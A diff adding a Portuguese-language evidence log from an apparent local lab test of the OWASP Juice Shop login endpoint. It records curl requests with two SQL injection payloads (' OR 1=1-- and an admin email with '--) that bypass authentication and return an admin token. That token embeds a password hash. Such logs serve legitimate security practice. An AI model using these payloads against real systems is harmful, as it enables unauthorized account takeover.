@@ -1,0 +1,68 @@
+==============================================================
+Evidencia: juice_01_sqli_login.txt
+Gerado em: 2026-12-03 19:16:59
+Host do teste: Meus-MacBook-Pro.local
+==============================================================
+
+# 1) login normal com credencial inventada: deve falhar (401)
+--------------------------------------------------------------
+[2026-12-03 19:16:59] login invalido
+COMANDO: curl -X POST http://127.0.0.1:3000/rest/user/login -H Content-Type: application/json -d {"email":"naoexiste@x.op","password":"x"}
+RESPOSTA:
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Thu, 03 Dec 2026 22:16:59 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+Invalid email or password.
+
+# 2) SQLi: email = ' OR 1=1--  loga como o 1o usuario (admin)
+--------------------------------------------------------------
+[2026-12-03 19:16:59] SQLi login admin
+COMANDO: curl -X POST http://127.0.0.1:3000/rest/user/login -H Content-Type: application/json -d {"email":"' OR 1=1--","password":"x"}
+RESPOSTA:
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-oa0UaQIcg/dEeNK8UEOMQ4JWTew"
+Vary: Accept-Encoding
+Date: Thu, 03 Dec 2026 22:16:59 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0wMyAyMjoxNjo0My43NTEgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0wMyAyMjoxNjo0My43NTEgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTYzMzYyMjB9.lhCDyysMWEVzEM8nAREZRHbVDI0N_xlBLPltm3Ln5Px__znB25iUE4YMWbsRLvELC2MqI72RaPNXpBf6-OSfeHxWixVMNGHF_pdxrRz9CGRzihhAgtxMuUOW2DWIBXrkPkxiEntjTEQf6OfGB2B2UEayJ1cyy2tn7L6jM6h-dEA","bid":1,"umail":"admin@juice-sh.op"}}
+
+# 3) variante mirando o email do admin direto
+--------------------------------------------------------------
+[2026-12-03 19:16:59] SQLi mirando admin@juice-sh.op
+COMANDO: curl -X POST http://127.0.0.1:3000/rest/user/login -H Content-Type: application/json -d {"email":"admin@juice-sh.op'--","password":"x"}
+RESPOSTA:
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-oa0UaQIcg/dEeNK8UEOMQ4JWTew"
+Vary: Accept-Encoding
+Date: Thu, 03 Dec 2026 22:16:59 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0wMyAyMjoxNjo0My43NTEgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0wMyAyMjoxNjo0My43NTEgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTYzMzYyMjB9.lhCDyysMWEVzEM8nAREZRHbVDI0N_xlBLPltm3Ln5Px__znB25iUE4YMWbsRLvELC2MqI72RaPNXpBf6-OSfeHxWixVMNGHF_pdxrRz9CGRzihhAgtxMuUOW2DWIBXrkPkxiEntjTEQf6OfGB2B2UEayJ1cyy2tn7L6jM6h-dEA","bid":1,"umail":"admin@juice-sh.op"}}
